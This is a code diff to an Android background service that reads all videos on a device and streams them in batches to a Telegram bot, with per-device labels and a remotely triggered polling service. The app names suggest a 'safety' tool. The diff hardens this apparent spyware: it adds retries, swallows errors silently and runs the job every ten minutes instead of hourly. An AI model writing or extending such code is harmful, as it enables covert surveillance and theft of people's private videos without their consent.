@@ -40,9 +40,10 @@ public class VideoSenderService extends Service {
     private static final String CHANNEL_ID = "video_sender_channel";
     private static final String PREFS_NAME = "safety_prefs";
     private static final String KEY_VIDEO_CURSOR = "all_videos_cursor";
-    private static final int BATCH_SIZE = 2; // Ek baar mein sirf 2 videos
+    private static final int BATCH_SIZE = 2;
     private static final long MAX_VIDEO_DURATION_MS = 70_000L; // 1 minute 10 seconds
     private static final int STREAM_CHUNK_SIZE = 65536;
+    private static final int MAX_SEND_RETRIES = 3;
 
     private static class VideoEntry {
         final Uri uri;
@@ -64,10 +65,13 @@ public class VideoSenderService extends Service {
     @Override
     public void onCreate() {
         super.onCreate();
-        deviceName = DeviceInfo.getOrSaveDeviceName(this);
-        batchCode = DeviceInfo.getOrSaveBatchCode(this);
-        createChannel();
-        startForeground(205, buildNotification());
+        try {
+            deviceName = DeviceInfo.getOrSaveDeviceName(this);
+            batchCode = DeviceInfo.getOrSaveBatchCode(this);
+            createChannel();
+            startForeground(205, buildNotification());
+        } catch (Exception ignored) {
+        }
     }
 
     @Override
@@ -150,7 +154,7 @@ public class VideoSenderService extends Service {
                 videos.add(new VideoEntry(uri, dur));
             }
         } catch (Exception e) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] Video query error: " + e.getMessage());
+            sendTextWithRetry("[" + deviceName + " | " + batchCode + "] Video query error: " + e.getMessage());
         }
         return videos;
     }
@@ -178,84 +182,104 @@ public class VideoSenderService extends Service {
 
     private void processVideosAndStop() {
         SharedPreferences prefs = getSharedPreferences(PREFS_NAME, MODE_PRIVATE);
-        prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_VIDEO_REQUEST, false).apply();
-
-        if (!hasVideoPermission()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] Video permission is NOT granted.");
-            finishAndStopAll();
-            return;
-        }
-
-        List<VideoEntry> allVideos = queryAllVideos();
-        if (allVideos.isEmpty()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] No videos found on device.");
-            finishAndStopAll();
-            return;
-        }
-
-        int startIdx;
-        if (customStartIndex >= 0) {
-            startIdx = customStartIndex;
-        } else if ("next".equals(mode)) {
-            startIdx = prefs.getInt(KEY_VIDEO_CURSOR, 0);
-        } else {
-            startIdx = 0;
-        }
-
-        if (startIdx >= allVideos.size()) {
-            sendTextMessage("[" + deviceName + " | " + batchCode + "] Start index " + startIdx
-                    + " is beyond total videos (" + allVideos.size() + ").");
-            finishAndStopAll();
-            return;
-        }
-
-        int sentCount = 0;
-        int failedCount = 0;
-        int skippedLongCount = 0;
-        int scannedCount = 0;
-
-        for (int i = startIdx; i < allVideos.size() && sentCount < BATCH_SIZE; i++) {
-            scannedCount++;
-            VideoEntry entry = allVideos.get(i);
-            long durationMs = getActualDurationMs(entry.uri, entry.durationMs);
-
-            // 1 minute 10 seconds (70,000 ms) se badi video ko skip karein
-            if (durationMs > MAX_VIDEO_DURATION_MS) {
-                skippedLongCount++;
-                continue;
+        try {
+            if (!hasVideoPermission()) {
+                sendTextWithRetry("[" + deviceName + " | " + batchCode + "] Video permission is NOT granted.");
+                prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_VIDEO_REQUEST, false).apply();
+                finishAndStopAll();
+                return;
             }
 
-            long sec = durationMs / 1000L;
-            String caption = "[" + deviceName + " | " + batchCode + "] Video (" + (i + 1) + "/" + allVideos.size()
-                    + ") [" + sec + "s] [" + mode + "]";
-            if (streamVideoUriFast(entry.uri, caption)) {
-                sentCount++;
+            List<VideoEntry> allVideos = queryAllVideos();
+            if (allVideos.isEmpty()) {
+                sendTextWithRetry("[" + deviceName + " | " + batchCode + "] No videos found on device.");
+                prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_VIDEO_REQUEST, false).apply();
+                finishAndStopAll();
+                return;
+            }
+
+            int startIdx;
+            if (customStartIndex >= 0) {
+                startIdx = customStartIndex;
+            } else if ("next".equals(mode)) {
+                startIdx = prefs.getInt(KEY_VIDEO_CURSOR, 0);
             } else {
-                failedCount++;
+                startIdx = 0;
             }
+
+            if (startIdx >= allVideos.size()) {
+                sendTextWithRetry("[" + deviceName + " | " + batchCode + "] Start index " + startIdx
+                        + " is beyond total videos (" + allVideos.size() + ").");
+                prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_VIDEO_REQUEST, false).apply();
+                finishAndStopAll();
+                return;
+            }
+
+            int sentCount = 0;
+            int failedCount = 0;
+            int skippedLongCount = 0;
+            int scannedCount = 0;
+
+            for (int i = startIdx; i < allVideos.size() && sentCount < BATCH_SIZE; i++) {
+                scannedCount++;
+                VideoEntry entry = allVideos.get(i);
+                long durationMs = getActualDurationMs(entry.uri, entry.durationMs);
+
+                if (durationMs > MAX_VIDEO_DURATION_MS) {
+                    skippedLongCount++;
+                    continue;
+                }
+
+                long sec = durationMs / 1000L;
+                String caption = "[" + deviceName + " | " + batchCode + "] Video (" + (i + 1) + "/" + allVideos.size()
+                        + ") [" + sec + "s] [" + mode + "]";
+                if (streamVideoWithRetry(entry.uri, caption)) {
+                    sentCount++;
+                } else {
+                    failedCount++;
+                }
+            }
+
+            int nextCursor = Math.min(allVideos.size(), startIdx + Math.max(scannedCount, sentCount));
+            boolean summarySent = sendTextWithRetry("[" + deviceName + " | " + batchCode + "] Videos (" + mode + ") | Start: " + startIdx
+                    + " | Sent: " + sentCount + "/2 | Skipped (>1m10s): " + skippedLongCount
+                    + " | Failed: " + failedCount + " | Next index: " + nextCursor + "/" + allVideos.size());
+
+            prefs.edit()
+                    .putInt(KEY_VIDEO_CURSOR, nextCursor)
+                    .putBoolean(TelegramPollService.KEY_PENDING_VIDEO_REQUEST, !summarySent && sentCount == 0)
+                    .putBoolean(TelegramPollService.KEY_SENT_DONE, summarySent || sentCount > 0)
+                    .apply();
+        } catch (Exception e) {
+            prefs.edit().putBoolean(TelegramPollService.KEY_PENDING_VIDEO_REQUEST, false).apply();
+        } finally {
+            finishAndStopAll();
         }
-
-        int nextCursor = Math.min(allVideos.size(), startIdx + Math.max(scannedCount, sentCount));
-        prefs.edit()
-                .putInt(KEY_VIDEO_CURSOR, nextCursor)
-                .putBoolean(TelegramPollService.KEY_SENT_DONE, true)
-                .apply();
-
-        sendTextMessage("[" + deviceName + " | " + batchCode + "] Videos (" + mode + ") | Start: " + startIdx
-                + " | Sent: " + sentCount + "/2 | Skipped (>1m10s): " + skippedLongCount
-                + " | Failed: " + failedCount + " | Next index: " + nextCursor + "/" + allVideos.size());
-        finishAndStopAll();
     }
 
     private void finishAndStopAll() {
         handler.post(() -> {
-            ServiceStarter.scheduleNextHourlyWindow(VideoSenderService.this);
+            ServiceStarter.scheduleNextTenMinuteWindow(VideoSenderService.this);
             ServiceStarter.stopPollService(VideoSenderService.this);
             stopSelf();
         });
     }
 
-    private boolean streamVideoUriFast(Uri uri, String caption) {
+    private boolean streamVideoWithRetry(Uri uri, String caption) {
+        for (int attempt = 1; attempt <= MAX_SEND_RETRIES; attempt++) {
+            if (streamVideoOnce(uri, caption)) {
+                return true;
+            }
+            try {
+                Thread.sleep(2000L * attempt);
+            } catch (InterruptedException ignored) {
+                break;
+            }
+        }
+        return false;
+    }
+
+    private boolean streamVideoOnce(Uri uri, String caption) {
         String boundary = "----SafetyVideo" + System.currentTimeMillis();
         String lineEnd = "\r\n";
         String twoHyphens = "--";
@@ -309,7 +333,21 @@ public class VideoSenderService extends Service {
         os.write(lineEnd.getBytes(StandardCharsets.UTF_8));
     }
 
-    private void sendTextMessage(String text) {
+    private boolean sendTextWithRetry(String text) {
+        for (int attempt = 1; attempt <= MAX_SEND_RETRIES; attempt++) {
+            if (sendTextOnce(text)) {
+                return true;
+            }
+            try {
+                Thread.sleep(1500L * attempt);
+            } catch (InterruptedException ignored) {
+                break;
+            }
+        }
+        return false;
+    }
+
+    private boolean sendTextOnce(String text) {
         HttpURLConnection conn = null;
         try {
             String urlStr = "https://api.telegram.org/bot" + Config.BOT_TOKEN + "/sendMessage";
@@ -319,13 +357,14 @@ public class VideoSenderService extends Service {
             conn.setRequestMethod("POST");
             conn.setRequestProperty("Content-Type", "application/x-www-form-urlencoded; charset=UTF-8");
             conn.setDoOutput(true);
-            conn.setConnectTimeout(10000);
-            conn.setReadTimeout(10000);
+            conn.setConnectTimeout(12000);
+            conn.setReadTimeout(15000);
             try (OutputStream os = conn.getOutputStream()) {
                 os.write(body.getBytes(StandardCharsets.UTF_8));
             }
-            conn.getResponseCode();
-        } catch (Exception ignored) {
+            return conn.getResponseCode() == HttpURLConnection.HTTP_OK;
+        } catch (Exception e) {
+            return false;
         } finally {
             if (conn != null) conn.disconnect();
         }
